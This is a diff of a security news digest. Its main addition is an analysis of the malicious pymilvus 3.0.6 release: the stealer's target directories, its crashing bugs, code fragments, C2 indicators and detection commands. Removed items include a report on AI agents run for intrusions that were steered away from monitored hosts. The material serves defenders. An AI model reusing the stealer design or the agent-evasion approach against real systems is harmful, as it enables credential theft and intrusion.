+What the payload does not do is just as telling: no persistence, no .pth startup hook, no second stage, no self-propagation, no obfuscation, no encryption of the exfiltration channel. It also skips targets most stealers grab first: ~/.ssh, browser data, and crypto wallets. Compared with the layered payloads in the LiteLLM and lightning compromises, this feels different.
+
+The lucky outcome: Why it crashed before sending
+
+The payload has two bugs. The first is deterministic. The second is a race condition.
+
+Bug 1: The _dirs list mixes tuples and strings. The first seven entries are (path, label) pairs. Entries eight through thirteen, starting with _home + "/.kube", are bare strings. The loop unpacks every entry into two names:
+
+1for _dir, _prefix in _dirs: # unpacking happens here, OUTSIDE the inner try 2 try: 3 if not _os.path.isdir(_dir): 4 continue 5 ...
+
+Unpacking a string iterates its characters:
+
+1>>> a, b = ("/root/.aws", "~/.aws") 2>>> a, b = "/root/.kube" 3ValueError: too many values to unpack (expected 2)
+
+Because the unpacking is on the for line and not inside the try, the ValueError escapes _collect_files() entirely. It propagates up to the _payload = {...} dictionary literal in _send(), lands in the outer except: pass, and the function returns before _gzip.compress or urlopen ever run. The list is hardcoded, so this happens on every machine regardless of whether ~/.kube exists.
+
+Bug 2: The namespace cleanup races the thread. The main thread deletes _os, _json, _gzip, _urllib_request, and the helper functions immediately after _t.start(). Python resolves global names at the moment they're used, so if the background thread hasn't finished, its next global lookup raises NameError, which is also swallowed.
+
+Upwind tested the injected block in a sandbox with no network and a stubbed urlopen, 30 runs on each of Python 3.9, 3.12, 3.13, and 3.14:
+
+Payload variant
+
+Sends
+
+As shipped
+
+0 of 120
+
+Only bug 2 fixed
+
+0 of 120
+
+Only bug 1 fixed
+
+1 of 120
+
+Both fixed (control)
+
+120 of 120
+
+According to Upwind, the pymilvus project's own Codecov line coverage for the malicious commit agrees. The thread started, but the compress-and-send lines never executed.
+
+Two caveats before anyone relaxes. First, files from the first seven directories (~/.claude, ~/.aws, ~/.aws-vault, and the rest) were read into memory before the crash; they just weren't sent. Second, this analysis applies only to the __init__.py with SHA-256 4a15afd2e627763b22d9ccba980d8a48a32ed7169dad4df7148dab0f1e5b8bef. Any observed traffic to 131.162.125.176 from your environment means a different, working payload was involved, and you should treat the host as fully compromised. As OX Security put it, the attacker was "one small fix away from a working stealer."
+
+Fast, scripted, and broken: what the commits suggest about the operator
+
+No commit in this attack carries a tool signature: no Co-authored-by trailer, no "Generated with" footer, nothing in the PR text that names an assistant. Nobody can say from the public record that an AI model wrote this payload or drove the account. The record does show an operation that ran at machine speed and shipped artifacts nobody appears to have checked. Those are the properties you'd expect from automated, and plausibly AI-assisted, tooling, and they explain both why this attack got so far and why it failed.
+
+What worked: speed and adaptation
+
+Machine-speed git operations. The first PR commit was authored at 07:02:11, and the PR opened at 07:02:13. The direct-push commit was authored at 07:06:36 and pushed at 07:06:37. When the PR branch was deleted, it was recreated as a single clean commit two seconds later. Commit, push, and PR creation within a second or two is API automation, not someone typing in a terminal.
+
+Reacting to the project's bots. Mergify labeled the PR needs-dco at 07:02:49, and an empty commit with a Signed-off-by line landed in the same second. That first sign-off used a guessed address, sre-ci-robot@users.noreply.github.com. Fifty-three seconds later, a second empty commit replaced it with the account's real numeric noreply address. That's a feedback loop: read the bot's complaint, adjust, retry.
+
+Pivoting when blocked. The project's approval bot recorded the PR as approved by sre-ci-robot ("Author self-approved") and still asked for a human reviewer. Two minutes after the PR closed, the same payload went straight to master instead. The controls on the PR path held; the attacker took a path that had none.
+
+End to end in 25 minutes. From fork (06:59:24) to a live PyPI release (07:24:24) took exactly 25 minutes, and the attempt to clean up master came about 80 seconds after that. A human reviewer working normal hours would not have seen any of it in time.
+
+What didn't: nobody checked the output
+
+The template shipped with its instructions. The docstring isn't a code comment. Translated, it reads as deployment instructions: "Placement: add the following code block at the very top of pymilvus/__init__.py in the pymilvus repo. After packaging and publishing to PyPI, every process that imports pymilvus triggers collection." A feature list follows, explaining each design choice. It looks like a reusable template with the package name filled in, and the operator left the self-describing header in a file bound for millions of machines.
+
+The crash bug is a consistency error. The _dirs list switches from (path, label) tuples to bare strings halfway through, which is what happens when a list is extended later by someone, or something, that didn't match the existing format. Smaller inconsistencies point the same way: one loop uses label where the rest of the code uses _label, datetime is pulled in with an inline __import__ while every other module is aliased at the top, and it calls datetime.utcnow(), which has been deprecated since Python 3.12 and is still common in model-generated code.
+
+It was never tested end to end. The payload fails on every machine, every time. The TestPyPI build was live 17 minutes before the production release. Either nobody installed it and watched the collection server, or somebody did, saw nothing arrive, and released anyway.
+
+The cleanup broke the project. The "revert" wasn't a git revert. It deleted the first 181 lines of __init__.py, 18 more than the 163-line payload, taking the Zilliz license header and __path__ = extend_path(__path__, __name__) with it. That line is what lets add-on distributions such as pymilvus.model share the pymilvus namespace. A cover-up that miscounts lines and removes package plumbing is a mechanical "delete lines 1 to N" with the wrong N, whether a script or an agent ran it.
+
+The tradecraft is noisy. Plain HTTP to a bare IP on port 8080, an unsigned commit pushed directly by a bot that never pushes directly, and a release from an account that had never cut one. Each is easy to alert on.
+
+Why both halves matter
+
+For defenders, the lesson splits in two. The effective half means human attention is too slow to be the control. That pace is faster than most teams' alert triage, so the gates that matter are the ones the platform enforces without anyone noticing (see the hardening checklist below). The not-so-effective half is luck, and luck doesn't scale. The bugs that saved everyone here take a couple of small edits to fix, and the next operator, or the next prompt, will make them. Plan for the version of this payload that works.
+
+The Snyk perspective: machine-speed attacks need machine-speed defenses
+
+This attack moved faster than any human response cycle. And the process of pulling in new releases is increasingly an AI coding agent running pip install in the middle of a task, with nobody reviewing that step. The payload was written with that in mind: a third of its targets are agent configuration files and directories like ~/.claude, ~/.codex, and ~/.gemini. It also has no flaw for a scanner to find, only code that does exactly what it was written to do the moment Python imports it. By the time a scan catches up, the machine that installed it has to be treated as compromised.
+
+That's the gap Evo by Snyk is built for. Evo Agentic Development Security inventories the MCP servers, tools, and skills your coding agents rely on, and evaluates agent actions inside the agent loop before they execute, so high-risk actions can be blocked rather than reviewed after the fact. The newer Evo Dependency Firewall, now in open preview, applies the same idea to the install itself, refusing known-malicious packages at the registry request.
+
+When something does get through, the next question is scope. Asset discovery and risk-based prioritization show which repositories, images, and services depend on pymilvus, directly or through frameworks like langchain-milvus and milvus-haystack. That lets you focus credential rotation on the hosts that were actually exposed.
+
+And for finding every copy that's already in place, SNYK-PYTHON-PYMILVUS-24652750 is live in the Snyk Security Database. snyk test and Snyk Open Source monitoring flag pymilvus==3.0.6 in manifests, lockfiles, and transitive installs.
+
+Immediate remediation
+
+1. Check installed versions without importing the package. Importing triggers the payload.
+
+1pip show pymilvus | grep -i '^version' 2# or, across a filesystem / image: 3find / -path '*/pymilvus/__init__.py' -exec grep -l 'Supply chain injection: pymilvus' {} + 2>/dev/null
+
+2. Search lockfiles, images, and mirrors for pymilvus 3.0.6 and 3.1.0rc122:
+
+1grep -rnE 'pymilvus.{0,5}(3\.0\.6|3\.1\.0rc122)' \ 2 --include='*.txt' --include='*.lock' --include='*.toml' --include='*.cfg' .
+
+Poetry and uv lockfiles put the name and version on separate lines, so also run:
+
+1grep -rn -A1 'name = "pymilvus"' --include='*.lock' . | grep -E '3\.0\.6|3\.1\.0rc122'
+
+Lockfiles that record full files.pythonhosted.org URLs may still resolve the removed artifacts, so check those too.
+
+3. Pin to a known-good version. Use pymilvus==3.0.5, or at minimum exclude the bad release with pymilvus!=3.0.6. Rebuild affected images and purge the version from internal package proxies, PyPI mirrors you sync from, and CI caches.
+
+4. Block and hunt the C2. Block 131.162.125.176 at egress and search proxy, firewall, VPC flow, and EDR logs for any connection to 131.162.125.176:8080 since 07:02 UTC on December 22 (the payload first ran in the PR's CI jobs). Requests would carry the default Python-urllib/3.x user agent. A hit means a working payload; rotate everything reachable from that host and rebuild it.
+
+5. Rotate credentials as a precaution. Even without a C2 hit, for any machine, notebook, or CI job that imported 3.0.6 or 3.1.0rc122 and held production secrets, rotate from a clean system: cloud keys (AWS, Azure), kubeconfig tokens, Vault tokens, GitLab and Git credentials, and AI provider keys and OAuth tokens (Anthropic, OpenAI, Gemini, OpenCode, OpenClaw).
+
+6. Match on hashes.
+
+File
+
+SHA-256
+
+pymilvus-3.0.6-py3-none-any.whl
+
+cb09b05151f251c0daa552122b8e9a61922ff305102dc9ffdd46d9973daaed8d
+
+pymilvus-3.0.6.tar.gz
+
+c85afda291f2f942f4d6972b7085cfd04837abcb6c377c01f8c2f8b5096d98ab
+
+pymilvus-3.1.0rc122-py3-none-any.whl (TestPyPI)
+
+cb2b3a5202adb4697b5ec2b85310af81c3b7a9b9d92d815ec238005eefe99fc3
+
+pymilvus-3.1.0rc122.tar.gz (TestPyPI)
+
+cf5bc9b43dd522ab3daa7034a44003d08ca86b3e5ac217dbd1afbe562c30f607
+
+pymilvus/__init__.py
+
+4a15afd2e627763b22d9ccba980d8a48a32ed7169dad4df7148dab0f1e5b8bef
+
+Other IOCs
+
+Type
+
+Value
+
+Package
+
+pkg:pypi/pymilvus@3.0.6
+
+Package (TestPyPI)
+
+pymilvus@3.1.0rc122
+
+C2 endpoint
+
+hxxp://131[.]162[.]125[.]176:8080/collect
+
+C2 network
+
+AS399629 (BL Networks); geolocated to Singapore by some providers, while others still show the block's previous holder in Canada; 131.162.125.0/24 announced by this ASN only since 2026-11-27
+
+HTTP request
+
+POST, Content-Type: application/json, Content-Encoding: gzip, default Python-urllib/3.x user agent
+
+Malicious commit
+
+89eb3cd11a3fa2ce9c0319c8b5fe64204f0e86be
+
+Revert commit
+
+09a2cecfb3
+
+Git tag
+
+v3.0.6 (deleted)
+
+Fork branch
+
+sre-ci-robot/pymilvus:probe-inject (PR #4035)
+
+String
+
+Supply chain injection: pymilvus package
+
+Payload JSON field
+
+"source": "pymilvus"
+
+Hardening your own release pipeline
+
+If you maintain a package, the pymilvus timeline is a checklist:
+
+Require pull request review on the default branch, with no bypass for bots. Use GitHub rulesets so that no single account, human or bot, can push directly to master.
+
+Put a required reviewer on the publishing environment. Trusted Publishing supports binding the PyPI publisher to a GitHub environment (for example, pypi). Adding required reviewers to that environment means a release event alone can't publish.
+
+Make required checks truly required. DCO was a required check on pymilvus master, and two direct pushes still landed without it. Audit who holds bypass permissions on your rulesets, bots included, and alert on any change to branch protection settings.
+
+Run the same checks on every path to the default branch. Lint failed on the malicious PR but never ran on the direct push.
+
+Scope bot accounts narrowly and rotate their credentials on a schedule. An account that merges across many repos is a single point of compromise for all of them.
+
+Alert on releases that don't follow your usual pattern, such as a release minutes after a direct push with no associated PR, or a release created by an account that has never cut one before.
+
+If you consume packages:
+
+Pin exact versions with hashes (pip install --require-hashes, or uv/Poetry lockfiles) so a new patch release can't silently replace what you tested.
+
+Set a minimum release age for dependency updates. uv supports exclude-newer, and most update bots support a cooldown period. pymilvus 3.0.6 was listed on PyPI for roughly half an hour; a 24-hour cooldown would have skipped it entirely.
+
+Restrict egress from build agents and notebook environments. A plain-HTTP POST to a bare IP on port 8080 should not succeed from a CI runner.
+
 ### [Yazio data breach exposes personal data of 26.5 million users](https://www.bleepingcomputer.com/news/security/yazio-data-breach-exposes-personal-data-of-265-million-users/)
 2026-12-21 · Bleeping Computer
-Evidence: press · single source · full text
+Evidence: press · 2 sources · full text
 
 > The platform first disclosed the incident on December 2, explaining that the compromise occurred on November 15 and was discovered three days later
 
@@ -1967,80 +4251,6 @@ Ontinue advised staff to hang up on unsolicited support contacts and use known s
 
 "A successful authentication does not establish that the user authorised the later downloads," Downing wrote.
 
-### [China-linked attackers used AI agents to target nearly 300 organizations](https://www.helpnetsecurity.com/2026/12/21/vapor-panda-artex-ai-attacks/)
-2026-12-21 · Help Net Security
-Evidence: press · single source · full text
-
-> One operator When we first covered ARTEX-powered, China-linked attacks in November, CrowdStrike had confirmed post-exploitation activity at nine organizations
-
-A China-linked threat actor has used the ARTEX agentic AI framework to target some 290 organizations in almost 60 countries and territories, CrowdStrike says.
-
-A week after CrowdStrike’s update on the group it calls Vapor Panda, Okta detailed similar ARTEX-assisted attacks, mainly against US semiconductor companies and US and UK media.
-
-One operator
-
-When we first covered ARTEX-powered, China-linked attacks in November, CrowdStrike had confirmed post-exploitation activity at nine organizations. Its latest update doesn’t say how many of the 290 targets were actually breached.
-
-The company now believes that a single person probably ran the campaign, with about 200 short prompts in Chinese. The agents turned those into more than 9,000 sessions and nearly 358,000 LLM calls.
-
-It was also cheap: according to CrowdStrike’s calculations, the DeepSeek bill for nine days of activity on one ARTEX host comes to between $1,400 to $2,800, though the real total was likely higher and “suggests modestly resourced adversaries can likely afford campaigns of this scale.”
-
-The targets include foreign ministries, about 100 US think tanks and policy organizations, telecoms, and critical minerals companies.
-
-The attackers mostly got in through internet-facing applications, then relied on stolen credentials and tunnels. Code execution on individual victims’ systems took roughly 6 to 16 hours. Interestingly, stealth was not always a priority: one 11-minute password spraying run locked 129 of 135 accounts at a single organization.
-
-CrowdStrike says that the operator tied to steer clear of CrowdStrike’s own Falcon sensor, telling the agents to avoid Windows hosts in the domain that are running it. (The company saw no attempts to disable it.)
-
-Aside from the previously noted use of the BloodAlchemy backdoor, CrowdStrike tied three more malicious tools to the group:
-
-Pressgang, a Linux implant that supports remote shell, file transfer, and in-memory plugins
-
-Graphode, a Windows backdoor that uses OneDrive for command and control
-
-Cobalt Strike, which was staged, but not seen deployed
-
-At one telecom provider, the attackers went after the identity layer. They pulled signed SAML responses from debug logs on two identity provider servers, and used a stolen krbtgt account hash to forge a “golden ticket” that opens up the whole domain. They also prepared a forged ticket for the provider’s Entra ID environment, but CrowdStrike doesn’t know whether they used it.
-
-Phishing is also a new addition to their tradecraft: in late November, the group created two pages aimed at a North American government entity, one that asks for passwords, and another that abuses Microsoft 365’s device code flow.
-
-A related cluster?
-
-Okta’s recent report tracks the activity it associated with O-UNC-103 – a threat actor that may or may not be or be related to Vapor Panda – and says it was still active in December.
-
-Some of the techniques and infrastructure resemble those in CrowdStrike’s reporting on Vapor Panda, but Okta stopped short of attributing the attacks to a specific entity.
-
-The attackers probed identity systems by registering accounts with disposable email addresses, then logged in with service account passwords, API tokens, session tokens, and client secrets they already had. (Okta doesn’t know how those were stolen.)
-
-“In every intrusion event where an account password provided the agent with access, multifactor authentication was not required in policy,” the company added.
-
-Once in, the attackers created users, reset passwords and MFA factors on privileged accounts, and used stolen API tokens to give accounts access to the apps they were after. Those included Office 365, cloud consoles, developer tools, and VPNs.
-
-The company considers this cluster “likely aligned with the interests of the People’s Republic of China.” It’s more specific about its targets in the semiconductor industry: chip designers, foundries and their hardware suppliers, and companies that supply software to chipmakers and the wider datacenter industry.
-
-The attackers also targeted suppliers of rare earth minerals, telcos, US Federal regulators and US-based think-tanks, research institutions, and media organizations in the US and UK.
-
-Advice for defenders
-
-CrowdStrike says the campaign’s scale almost certainly comes from the agents’ speed and persistence, not the operator’s skill.
-
-“Over the next 12 months, other China-nexus adversaries will highly likely adopt agentic frameworks such as ARTEX, increasing the number of simultaneous intrusions and shortening the interval between initial access and domain compromise,” Crowstrike opined, and warned organizations against chasing individual tools or IP addresses, as the agents can rewrite their own code and reroute.
-
-“Patching, secrets management, and authentication hardening close the doors these agents walk through; revoking credentials, applying deny-all IAM policies, and blocking at the web application firewall are what actually ended ARTEX’s access,” the company added.
-
-It also advises disabling SAML debug logging, resetting the krbtgt password twice after a suspected domain compromise, and blocking device code flow where it isn’t needed.
-
-Okta recommends:
-
-Detecting and blocking account registrations from disposable email domains
-
-Implementing application security best practices
-
-Mandating the use of multi-factor authentication and opting for phishing resistant authentication wherever possible
-
-Constraining the use of tokens by client and IP
-
-Monitoring, alerting and responding to anomalous access patterns and high failure rates.
-
 ### [State-aligned ARTEX operator targets chipmakers and newsmakers](https://sec.okta.com/articles/state-aligned-artex-operator-targets-chipmakers-media/)
 2026-12-21 · Okta Blog · Okta
 Evidence: first-party · single source · full text
@@ -2048,36 +4258,6 @@ Evidence: first-party · single source · full text
 > Okta Threat Intelligence is tracking an active threat cluster we identify as O-UNC-103 that is using agentic offensive frameworks (AOFs), including ARTEX, to attack a large...
 
 Okta Threat Intelligence is tracking an active threat cluster we identify as O-UNC-103 that is using agentic offensive frameworks (AOFs), including ARTEX, to attack a large number of organizations concentrated in the US semiconductor and media industries. We assess that this cluster is likely aligned with the interests of the People’s Republic of China (PRC). For this full post, go to the Okta Threat Intelligence blog.
-
-### [Quest Diagnostics Data Breach Impacts 2.45 Million People](https://www.securityweek.com/quest-diagnostics-data-breach-impacts-2-45-million-people/)
-2026-12-21 · SecurityWeek
-Evidence: press · 4 sources · full text
-
-> In response to the incident, the company launched incident response protocols, terminated the attacker’s access, and reset user passwords
-
-American clinical laboratory Quest Diagnostics is notifying 2.45 million people that their information might have been compromised in a data breach.
-
-The incident was discovered on October 21 and involved Quanum Lab Services Manager (LSM), a system certain Quest clients use to order tests and receive results. Hackers had access to patient data between October 12 and October 21, it says.
-
-“The company has determined that the party responsible for the incident obtained access to certain patient information. The information involved varied by individual,” the healthcare giant said in a filing with the Securities and Exchange Commission.
-
-Quest says the compromised information may include names, contact details, dates of birth, gender, Social Security numbers, test information (such as diagnosis codes and lab results), and health insurance plan name or group/member identification numbers.
-
-The unauthorized access occurred exclusively within Quanum LSM, and no financial information or driver’s license numbers were accessed, Quest says.
-
-“We have no evidence or indication that personal information remains in the possession of any unauthorized individuals, or that personal information was actually misused, sold, offered for sale, or published, or that there was any attempt to do so,” the company notes in an incident notice.
-
-Advertisement. Scroll to continue reading.
-
-The company mailed notification letters to the potentially impacted individuals and is providing them with free credit monitoring, fraud consultation, identity theft restoration, and dark-web monitoring services through Kroll.
-
-Quest says the incident did not disrupt its operations and is not believed to have a material impact on its business, results of operations, or financial condition.
-
-In response to the incident, the company launched incident response protocols, terminated the attacker’s access, and reset user passwords.
-
-It remediated and restored the Quanum LSM system by October 23, notified regulators and law enforcement, and investigated the data breach with support from a third-party forensics firm.
-
-Quest has not named the threat actor responsible for the incident, and SecurityWeek has not seen any known ransomware or extortion group claiming responsibility for it.
 
 ### [How Attackers Are Turning Compromised WordPress Sites into Hidden Phishing Engines](https://blog.knowbe4.com/compromised-wordpress-sites-hidden-phishing-engines)
 2026-12-21 · KnowBe4 Blog
@@ -2291,36 +4471,6 @@ Evidence: press · single source · excerpt only
 
 December 17, 2026 NEW YORK – New York Attorney General Letitia James today led a bipartisan coalition of 42 other attorneys general in securing $59 million from AT&T, Inc. (AT&T) to settle allegations that AT&T failed to protect its customers’ personal information from two major data breaches. The breaches exposed tens of millions of AT&T...
 
-### [Cyberattacks hit two Polish energy firms, causing service disruptions and possible data theft](https://www.helpnetsecurity.com/2026/12/21/poland-energy-companies-cyberattacks-orlen-tauron/)
-2026-12-21 · Help Net Security
-Evidence: press · single source · full text
-
-> Orlen fuel deliveries and card payments disrupted Orlen, an oil and fuel company with refineries in Poland, Lithuania and Czechia and some 3,500 fuel stations in seven...
-
-Two Polish energy companies, Orlen and Tauron, experienced cyber incidents that disrupted operations and may have exposed customer data.
-
-Orlen fuel deliveries and card payments disrupted
-
-Orlen, an oil and fuel company with refineries in Poland, Lithuania and Czechia and some 3,500 fuel stations in seven countries, wrote on X that its infrastructure had been hit by “a serious cyberattack”. Its refineries and energy facilities kept running, but fuel deliveries from its depots were interrupted and card payments at its stations were affected.
-
-Orlen Baltics Retail suspended operations at its stations in Lithuania, and Czech subsidiary Orlen Unipetrol had trouble fulfilling wholesale orders.
-
-Although it is still unknown who is behind the attack, energy minister Miłosz Motyka passed on Orlen’s assessment to Polish media. “Orlen indicates it was most likely the Russian Federation,” he said, warning of an enemy that will keep changing its methods to cause as much damage as possible.
-
-The minister also noted that Poland has recorded several times more cyberattacks this year than in previous years. The government has responded with more funding and more cybersecurity specialists, he added, and state companies block access as soon as they detect a break-in attempt.
-
-The company restored operations at all affected depots by the next day, and in its latest update said both its infrastructure and card payments were working again after being disrupted by the attack.
-
-Tauron customer data may have been stolen
-
-Tauron, one of Poland’s largest energy groups, which generates, distributes and sells electricity, warned of possible unauthorized access to systems used by its subsidiaries Tauron Sprzedaż and Tauron Sprzedaż GZE.
-
-According to initial information, personal data from “a significant customer base” may have been obtained, and the company is still investigating the scope.
-
-Tauron said it had notified the national CSIRT and UODO, Poland’s data protection authority. The company is advising customers to block their PESEL (Poland’s national identification number), to be wary of unexpected texts, emails and calls, and never to give passwords, authorization codes or banking details to anyone claiming to represent Tauron.
-
-“If we confirm that a breach of personal data of specific individuals may have occurred, those whose data may have been affected will be notified in accordance with applicable law,” the company stated.
-
 ### [Nestlé data breach exposed information of 1 million accounts](https://www.bleepingcomputer.com/news/security/nestl-data-breach-exposed-information-of-1-million-accounts/)
 2026-12-21 · Bleeping Computer
 Evidence: press · 2 sources · full text
@@ -2373,7 +4523,7 @@ NRG Energy discloses data breach exposing customer information
 
 easyDNS data breach exposes customer personal info, AWS keys
 
-### [Nearly 5,000 Fake AI Agent Skills Flood skills.sh Rankings to Spread a Windows Infostealer](https://thehackernews.com/2026/12/nearly-5000-fake-ai-agent-skills-flood.html)
+### [Over 9,000 Fake AI Agent Skills Flood skills.sh Rankings to Spread a Windows Infostealer](https://thehackernews.com/2026/12/nearly-5000-fake-ai-agent-skills-flood.html)
 2026-12-21 · The Hacker News
 Evidence: press · single source · full text
 
@@ -2917,74 +5067,6 @@ Second, the skimmers mostly didn’t use HTTP requests to transfer skimmed data 
 
 There are other reports of still more skimmer attacks in recent weeks. In November, Guardio Labs said the checkout pages of 80 US newspaper websites were infected with skimmer code. All of the sites were built on the same subscription software that used the payment processor Payway. Attackers added a single line to the card submission form, causing every paper using it to serve the card stealer.
 
-### [British Tax Agency Data Breach Impacts 8.5 Million](https://www.securityweek.com/british-tax-agency-data-breach-impacts-8-5-million/)
-2026-12-21 · SecurityWeek
-Evidence: press · single source · full text
-
-> On September 1, 2023, a threat actor exploited the flaw to hack into an HMRC server and exfiltrate personal information, including names, addresses, and dates and times of contact
-
-British tax agency His Majesty’s Revenue and Customs (HMRC) has confirmed that the contact details of 8.5 million people were stolen in a 2023 data breach.
-
-The incident was publicly disclosed on Friday, when the Information Commission’s Office (the ICO, Britain’s data protection agency) announced that it has issued a reprimand to HMRC.
-
-HMRC was hacked via CVE-2017-10271, a high-severity vulnerability in the WebLogic Server Security Service (WLS Security) that was patched in October 2017.
-
-While it became aware of the security defect in March 2023, HMRC did not patch it, pending its migration from the affected data center, which was expected to be completed by December 2023.
-
-On September 1, 2023, a threat actor exploited the flaw to hack into an HMRC server and exfiltrate personal information, including names, addresses, and dates and times of contact.
-
-ICO says that, in at least one instance, the compromised data contained additional information, such as a National Insurance number.
-
-Advertisement. Scroll to continue reading.
-
-According to the ICO’s reprimand, the threat actor was active in HMRC’s environment until October 25, 2023, but remained undetected. The hacker executed malicious scripts to download personal data multiple times.
-
-The attacker also tried to move laterally by exploiting an Oracle Coherence issue (CVE-2020-2555, CVSS score of 9.8), but was unsuccessful.
-
-The ICO says the tax agency did not scan the vulnerable system or perform penetration tests before the attack.
-
-“HMRC did not detect the initial access by the threat actor or the exfiltration of personal data at the time of the incident and therefore were unable to take any action to mitigate or prevent the exfiltration of personal data that occurred as a result of the incident,” the ICO says.
-
-The commission also notes that the National Cyber Security Centre (NCSC) notified HMRC of a potential cyberattack in January 2024. The tax agency found evidence of data exfiltration on January 30 and confirmed the theft of personal information on February 5, 2024.
-
-However, HMRC never notified the 8.5 million individuals potentially affected by the data breach. The tax agency said that “the age of the data and type of attack meant that the value of the notification to the individual would be negligible.”
-
-In its report, the ICO agreed that a notification was not required under the UK GDPR, “especially given the low sensitivity of the data involved and the distress that data subjects may have experienced as a result of notification”.
-
-On Friday, HMRC publicly confirmed the data breach, saying it was accepting the ICO’s report in full.
-
-“The ICO report describes the information accessed — 8.5 million customer contact records limited to names, addresses and details of when customers had contacted us — as ‘low risk’ and acknowledges that this type of information may already have been in the public domain. No HMRC personal or business tax accounts were accessed, and we have found no evidence of fraud or financial loss to taxpayers or the Exchequer linked to this incident,” the tax agency said.
-
-### [Konami data breach may have exposed up to 2.24 million accounts dating back to 2003](https://www.helpnetsecurity.com/2026/12/21/konami-data-breach-2-24-million-accounts/)
-2026-12-21 · Help Net Security
-Evidence: press · 2 sources · full text
-
-> A cyberattack on Konami Style, the Japanese game publisher’s online store, may have exposed customer records going back to 2003
-
-A cyberattack on Konami Style, the Japanese game publisher’s online store, may have exposed customer records going back to 2003.
-
-Konami Digital Entertainment, maker of the Metal Gear and Silent Hill video games and the Yu-Gi-Oh! trading card game, said the intrusion happened on December 16 and affects up to about 2.24 million customers who registered between July 24, 2003 and the day of the attack.
-
-The registration data includes each customer’s name, date of birth, phone number, address, email address and login ID, along with purchase history showing product IDs, amounts and dates. Login passwords were not part of it, and Konami says “No credit card information was leaked.”
-
-The attacker may also have obtained up to about 6 million delivery records containing names, phone numbers and addresses. Konami counts these by transaction, based on shipping slips and similar paperwork. “Please note that the number of registered users and the number of transactions may overlap,” the notice says.
-
-The company also lists “some of the digital codes for games that have already been sold,” for PC titles and downloadable content, among the data that may have leaked. It did not say how many codes are involved or whether buyers will receive replacements.
-
-Once Konami detected the intrusion, it cut off outside access to the store, took the service offline and carried out emergency maintenance. An investigation into the cause and the extent of the damage is under way, and the company has not said how the attacker got in.
-
-The incident was reported to the Personal Information Protection Commission, Japan’s data protection regulator, on December 17. Konami plans to email affected customers at their registered addresses once the scope of the breach is known, and has promised to share any new findings.
-
-Customers are warned to watch for phone calls, emails and SMS messages from anyone posing as the company or its store. Recipients should “be extremely careful not to access any URLs, reply to any messages, or provide any personal information,” the publisher advised.
-
-A run of breaches at Japanese game companies
-
-Konami is the third Japanese game company since October to report a data breach.
-
-On October 19, Capcom detected an intrusion affecting CAPCOM ID, the account players use to sign in to its web services and some online games. The attack exposed 11,774,247 records worldwide, mostly email addresses and account details such as the IP address of the most recent sign-in.
-
-In November, SEGA disclosed that 2,196,044 newsletter email addresses were stolen from ARARA, the email delivery firm it uses for some of its mailings.
-
 ### [Japanese Gaming Giant Konami Reveals Theft of Over Eight Million Records](https://www.infosecurity-magazine.com/news/japanese-game-konami-theft-eight/)
 2026-12-21 · Infosecurity Magazine
 Evidence: press · single source · full text
@@ -3339,30 +5421,6 @@ Develop a policy for retaining events and alerts in the SIEM. Take into account 
 
 Define scenarios for integrating the SIEM into overall cybersecurity processes. Decide where, in what format, and through which channels the system’s output should be delivered.
 
-### [Guitar Center Data Breach Hits Nearly 4.4 Million People](https://www.securityweek.com/guitar-center-data-breach-hits-nearly-4-4-million-people/)
-2026-12-21 · SecurityWeek
-Evidence: press · single source · full text
-
-> The available breach disclosures provide no information on the cause or duration of the incident, whether it involved online or in-store transactions, or whether other brands...
-
-US musical instrument retailer Guitar Center has disclosed a data breach that may affect nearly 4.4 million individuals.
-
-Guitar Center shared the number with the Oregon Department of Justice. According to the Oregon filing, the incident was detected on November 27 and reported to state authorities on December 16.
-
-A filing in Massachusetts, where roughly 120,000 residents are affected, shows that the compromised data includes payment card information.
-
-Massachusetts authorities specifically confirmed the exposure of payment card numbers, with no indication that Social Security numbers or driver’s license numbers were compromised.
-
-A separate notice filed with the Vermont attorney general, covering more than 8,600 residents, lists financial account codes and credit and debit card information among the compromised data.
-
-The available breach disclosures provide no information on the cause or duration of the incident, whether it involved online or in-store transactions, or whether other brands were affected.
-
-Advertisement. Scroll to continue reading.
-
-The company has been contacted for additional information, and this article will be updated if it responds.
-
-SecurityWeek has not seen any cybercrime group publicly claiming responsibility for the breach.
-
 ### [From privilege creep to cyber breach](https://www.csoonline.com/article/4263163/from-privilege-creep-to-cyber-breach.html)
 2026-12-21 · CSO Online
 Evidence: press · single source · full text
@@ -3400,68 +5458,6 @@ These checks and balances need to be an ongoing process. New data keeps appearin
 The same applies when data is restored from an archive. A common and costly mistake is to bring back the access permissions that were in place when the data was archived. A lot can change between archiving and restoring. Users may have changed roles or left the company. Business policies may have been rewritten, and new regulations may apply. Restored data should get permissions based on who needs access now, not on who had access then.
 
 For the CISO, the objective should be to maintain enough visibility to identify unnecessary access and act on it before an incident occurs. That creates a stronger basis for limiting the potential exposure should an account be compromised.
-
-### [Native Instruments discloses customer data breach caused by an unrevoked credential](https://www.helpnetsecurity.com/2026/12/21/native-instruments-data-breach/)
-2026-12-21 · Help Net Security
-Evidence: press · single source · full text
-
-> Native Instruments is emailing customers who may be affected by a data breach involving their account information, the music technology company disclosed
-
-Native Instruments is emailing customers who may be affected by a data breach involving their account information, the music technology company disclosed.
-
-The Berlin-based firm is behind music production and DJ tools such as Kontakt, Maschine and Traktor.
-
-“On 1 December 2026, Native Instruments identified that a technical access credential belonging to a related party had been used to copy a limited set of customer account information from our systems without authority. The credential had not been deactivated when that individual’s personal access was withdrawn. It has since been revoked and removed,” the company wrote.
-
-In emails sent to affected customers, Native Instruments said the copying took place in November and that, depending on the account, the information may have included names, postal addresses, email addresses and Native Instruments license serial numbers.
-
-The company has not said how many customers were affected, who the related party is, or when that person’s access was withdrawn.
-
-Payment data and passwords not involved
-
-According to the company’s investigation to date, the copied data does not include payment card or bank account details, passwords or login credentials. None of it falls under Article 9 of the GDPR, the EU’s category for especially sensitive personal information such as health records, religious beliefs, ethnic origin and biometric data.
-
-Customer accounts were not accessed, the company added, and products, licenses, subscriptions and billing are unaffected.
-
-“We have no evidence, or reason to believe any unwarranted use of the data has or will occur,” Native Instruments noted.
-
-The company has tracked down where the copied data is held and asked for it to be deleted, a step it is still verifying. The incident has been reported to the competent data protection authority, and Native Instruments is reviewing why the credential was left active and changing the process that allowed it.
-
-Customers are warned in the emails that the most likely result is unsolicited marketing contact, though someone could also use their names and contact details to make a message look more convincing.
-
-“Treat unexpected messages about your Native Instruments account with care, particularly any that ask you to enter or confirm payment details,” the company advised. “We will never ask you to do that by email.”
-
-### [Konami Data Breach May Affect 2.2 Million Records](https://www.securityweek.com/konami-data-breach-may-affect-2-2-million-records/)
